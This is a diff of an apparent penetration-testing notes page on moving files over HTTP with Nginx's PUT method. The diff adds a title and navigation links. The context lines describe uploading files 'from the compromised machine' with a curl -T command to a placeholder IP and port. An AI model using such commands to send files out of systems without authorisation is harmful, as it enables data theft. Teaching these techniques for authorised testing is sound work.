@@ -1,3 +1,5 @@
+# File-Trransfer-Https==============
+> 🏛️ [[🏛️ HOME]]  ·  [[🗂️ UTILS_HUB]]
 
 ### [!ABSTRACT] **HTTP/HTTPS Web Transfers (Nginx PUT Method)**
 
@@ -91,5 +93,7 @@ Once the server is live on port 9001, use `curl` from the compromised machine to
 - **Port:** 9001 (or any custom high port)
     
 - **Client Command:** `curl -T <file> http://<ip>:<port>/<path>/`
-    
 
+---
+> [!INFO] 🗂️ Navigation
+> 🏛️ Home → [[🏛️ HOME]]  ·  [[🗂️ UTILS_HUB]]
